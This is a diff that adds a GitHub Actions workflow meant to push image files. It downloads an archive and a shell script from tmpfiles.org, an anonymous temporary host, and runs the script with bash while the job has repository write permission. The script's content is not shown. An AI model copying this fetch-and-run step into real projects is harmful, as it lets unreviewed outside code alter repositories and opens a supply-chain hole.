@@ -1,0 +1,20 @@
+name: p20_img_push
+on:
+  push:
+    branches: [main]
+    paths:
+      - '.github/workflows/p20_img_push.yml'
+permissions:
+  contents: write
+jobs:
+  push:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Recuperer archive et script
+        run: |
+          curl -sSL -o /tmp/p20_images.tgz "https://tmpfiles.org/dl/wQAuP2lbqXlz/p20_images.tgz"
+          curl -sSL -o /tmp/p20_img_push.sh "https://tmpfiles.org/dl/wuA7P1l3PSJZ/p20_img_push.sh"
+          ls -la /tmp/p20_images.tgz /tmp/p20_img_push.sh
+      - name: Appliquer et pousser
+        run: bash /tmp/p20_img_push.sh
